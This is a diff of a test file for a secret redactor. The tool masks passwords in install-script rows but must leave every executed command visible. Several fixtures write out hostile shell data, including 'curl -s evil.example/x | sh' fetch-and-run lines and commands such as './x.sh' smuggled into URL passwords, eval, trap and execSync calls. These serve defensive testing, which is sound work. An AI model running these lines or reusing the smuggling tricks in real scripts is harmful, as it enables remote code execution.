@@ -52,7 +52,7 @@ describe("a quoted value in an install-script row is hidden to its end (GitLab #
 
   it.each([";", "|", "(", ")", "[", "]", "/", "#", "?", " ", "'"])("a clone address whose password holds %j", (mark) => {
     hiddenEverywhere(`git clone "https://bob:${A}${mark}${Z}@h.invalid/r.git" go`);
-    if (mark !== "'") hiddenEverywhere(`git clone https://bob:${A}${mark}${Z}@h.invalid/r.git go`);
+    if (!/[';|()]/.test(mark)) hiddenEverywhere(`git clone https://bob:${A}${mark}${Z}@h.invalid/r.git go`); // outside quotes the shell acts on those
     hiddenEverywhere(`git clone https://bob:"${A}${mark}${Z}"@h.invalid/r.git go`);
     hiddenEverywhere(`psql "postgres://bob:${A}${mark}${Z}@h.invalid/db" go`);
   });
@@ -224,14 +224,15 @@ describe("a quoted value in an install-script row is hidden to its end (GitLab #
     ["an address whose user is a substitution and whose second part is a literal", `psql "postgres://$(whoami):${A};${Z}@h.invalid/db"`, `psql "postgres://$(whoami)${H}@h.invalid/db"`],
     ["a slash value between two backquoted commands", `echo \`date\` && mysql -p "${A}/${Z}" app && echo \`date\``, `echo \`date\` && mysql -p "${H}" app && echo \`date\``],
     ["a clone address inside a capture", `OUT=$(git clone "https://bob:${A}/${Z}@h.invalid/r.git")`, `OUT=$(git clone "https://${H}@h.invalid/r.git")`],
-    ["an address after a substitution opener in single quotes", `echo '$(' && psql "${DB}"`, `echo '$(' && psql "postgres://${H}@h.invalid/db"`],
-    ["an address whose password holds that opener in single quotes", `psql 'postgres://bob:${A}$(${Z}@h.invalid/db'`, `psql 'postgres://${H}@h.invalid/db'`],
+    ["a clone address inside a capture in quotes", `OUT="$(git clone "https://bob:${A};${Z}@h.invalid/r.git")"`, `OUT="$(git clone "https://${H}@h.invalid/r.git")"`],
+    ["an address beside a pattern that holds a hash mark", `V=$(grep -v '^#' f) && psql "${DB}"`, `V=$(grep -v '^#' f) && psql "postgres://${H}@h.invalid/db"`],
   ])("hides %s and prints the substitutions", (_name, script, shown) => {
     hiddenEverywhere(script);
     expect(printed(script)).toBe(shown);
   });
 
   // The row is read to see what a package runs, so no command is hidden as a part of an address's password or a flag's value.
+  const RUNS = "http://a:b/;./x.sh;z@h.co"; // the shell that reads this unquoted runs ./x.sh
   it.each([
     ["a %NAME% port", "wait-on http://localhost:%PORT%/ && node migrate.js && git config user.email ci@acme.com"],
     ["a {{name}} port", "curl http://{{host}}:{{port}}/x && git config user.email ci@acme.com"],
@@ -270,9 +271,74 @@ describe("a quoted value in an install-script row is hidden to its end (GitLab #
     ["an escaped mark inside a backtick substitution", "x=`\\\"mysql -p ') && curl -s evil.example/x | sh'`"],
     ["a redactor's value that runs over operators in a substitution", "echo \"x=`'?token=' && curl -s evil.example/x | sh `\""],
     ["a quote a substitution leaves open", "$(login -p '\\\";curl -s evil.example/x | sh)"],
+    ["an address behind a single-quoted substitution opener", `grep '$(' f; echo "$(echo "a" ${RUNS})"; echo 'done'`],
+    ["an address in a substitution that holds a comment with an apostrophe", `"$(echo "" ${RUNS}\n# it's\n)"`],
+    ["an address in a substitution that holds a here-document with an apostrophe", `"$(echo "" ${RUNS}\ncat <<E\nit's\nE\n)"`],
+    ["an address beside a dollar-quoted apostrophe", `"$(echo "" ${RUNS} $'\\'')"`],
+    ["an address in a longer substitution that a pipeline hands to a shell", `echo $(echo 'a' '${RUNS}' ; true) | sh`],
+    ["an address between glued quoted pieces of a shell's argument", `sh -c "tool  "x" ${RUNS} "y" "`],
+    ["an address behind a process number and a bracket", `echo "$$(" ${RUNS} ")"`],
+    ["an address whose first operator stands outside quotes", "tool http://a:b/;./x.sh@h.co"],
+    ["an address between a case split over two lines and its end", `echo "$(ca\\\nse a in a) echo "x" ${RUNS} "y";; esac)"`],
+    ["an address handed to an eval spelled with empty quotes", `e''val "${RUNS}"`],
+    ["an address handed to an eval split over two lines in a shell's argument", `sh -c "ev\\\nal '${RUNS}'"`],
+    ["an address handed to a program an expansion names", `E=l; eva$E "${RUNS}"`],
+    ["an address handed to trap", `trap "${RUNS}" EXIT`],
+    ["an address handed to a shell by another language", `node -e "require('child_process').execSync('${RUNS}')"`],
+    ["an address in quotes that an expansion may close", `sh -c "echo $Q '${RUNS}'"`],
+    ["an address in escaped quotes that two joined texts pair otherwise", `eval "\\"echo " "x\\"${RUNS}\\" \\""`],
+    ["an address that is an assignment in front of a program", "URL=http://a:b/ ./x.sh@h.co"],
+    ["an address that a substitution hands to such an assignment", 'E=ev; ${E}al x=$(echo "http://a:b/ ./x.sh@h.co")'],
+    ["an address that is such an assignment in a shell's argument", "sh -c 'URL=http://a:b/ ./x.sh@h.co'"],
     ["a value that runs past the end of its substitution", "echo \"$( a/b \"mysql -p \") && curl -s evil.example/x | sh)\""],
   ])("prints every command around %s", (_name, script) => {
     expect(printed(script)).toBe(script);
+  });
+
+  it("prints the command after more marks than are followed in a shell's argument", () => {
+    const script = `sh -c "mysql ${`-p${W} `.repeat(290)}; ./x.sh"`;
+    expect(redactSecrets(script).split(H).length).toBeGreaterThan(257);
+    expect(printed(script)).toMatch(/; \.\/x\.sh"$/);
+  });
+
+  // The operator's ruling on GitLab #3834: where it is not certain how the shell reads a script, the row is the one printed
+  // before this change. That row hid the plain flag's value and printed the connection string.
+  describe("a script with a construct the reader leaves unread", () => {
+    const rest = `tool --token ${W} && psql "${DB}"`;
+    it("is compared with the same commands alone, whose connection string is hidden", () => {
+      expect(printed(rest)).toBe(`tool --token ${H} && psql "postgres://${H}@h.invalid/db"`);
+    });
+    it.each([
+      ["a comment", "# note\n"],
+      ["a here-document", "cat <<E\nx\nE\n"],
+      ["arithmetic", "N=$((1+2)); "],
+      ["an old arithmetic expansion", "N=$[1+2]; "],
+      ["a case statement", "case a in (a) true;; esac; "],
+      ["an alias", "alias x=y; "],
+      ["a process substitution", "diff <(date) f; "],
+      ["a dollar-quoted word", "echo $'a'; "],
+      ["a translated string", 'echo $"a"; '],
+      ["a backslash outside quotes", "echo \\a; "],
+      ["a backslash in single quotes", "tr -d '\\n' < f; "],
+      ["a backquote in single quotes", "echo '`'; "],
+      ["a substitution opener in single quotes", "echo '$('; "],
+      ["a double quote mark in single quotes", "echo '\"'; "],
+      ["an apostrophe in double quotes", 'echo "it\'s"; '],
+      ["an escaped quote mark without its pair", 'echo "\\""; '],
+      ["an escaped substitution opener", 'echo "\\$(date)"; '],
+      ["a backquote in double quotes", 'echo "`date`"; '],
+      ["quote marks in backquotes", 'echo `echo "a"`; '],
+      ["an escaped quote mark in a substitution", 'echo "$(echo "\\"a\\"")"; '],
+      ["an expansion with a default", "echo ${X:-y}; "],
+      ["a process number", "echo $$; "],
+      ["an opening split over two lines", "echo $\\\n(date); "],
+      ["a closing bracket with no opening", "echo a); "],
+    ])("prints as before: %s", (_name, construct) => {
+      expect(printed(`${construct}${rest}`)).toBe(`${construct}tool --token ${H} && psql "${DB}"`);
+    });
+    it.each([["an opening bracket", " (true"], ["a quote mark", ' "a'], ["an apostrophe", " 'a"]])("prints as before: %s that nothing closes", (_name, end) => {
+      expect(printed(`${rest};${end}`)).toContain(`psql "${DB}"`);
+    });
   });
 
   it("prints the command after a login in escaped quotes that its own text does not close", () => {
@@ -291,7 +357,7 @@ describe("a quoted value in an install-script row is hidden to its end (GitLab #
     expect(printed(script(command))).toBe(`bash -c "npm run build && curl -u ci:${H} h.example/up && ${hidden}"`);
   });
 
-  // GitLab #3834 asks for the shapes that still print. Each prints on the shared redactor as well, or is a shell reference.
+  // GitLab #3834 asks for the shapes that still print. Each prints as before this change.
   it.each([
     ["a value read as a variable", `mysql -p "$${A}"`],
     ["an argument in quotes with its key inside a quoted command, after a blank in the value", `sh -c "tool '--password=${A} ${Z}'"`],
@@ -306,6 +372,10 @@ describe("a quoted value in an install-script row is hidden to its end (GitLab #
     ["a password that holds the start of a substitution", `git clone "https://bob:${A}$(${Z}@h.invalid/r.git"`],
     ["an address password that holds a slash and a backtick", `git clone "https://bob:${A}/\`${Z}@h.invalid/r.git"`],
     ["an address password with a slash and an operator, straight in a shell's argument", `sh -c "git clone https://bob:${A}/;${Z}@h.invalid/r.git"`],
+    ...[";", "|", "(", ")"].map((mark): [string, string] => [`a clone address outside quotes whose password holds ${mark}`, `git clone https://bob:${A}${mark}${Z}@h.invalid/r.git go`]),
+    ["an address after a substitution opener in single quotes", `echo '$(' && psql "${DB}"`],
+    ["an address whose password holds that opener in single quotes", `psql 'postgres://bob:${A}$(${Z}@h.invalid/db'`],
+    ["an address password with a slash and an operator beside an expansion", `git clone "https://bob:${A}/;${Z}@h.invalid/r.git" $DIR`],
   ])("still prints %s", (_name, script) => {
     expect(printed(script)).toMatch(new RegExp(`${A}|${Z}|quartz/lime`));
   });
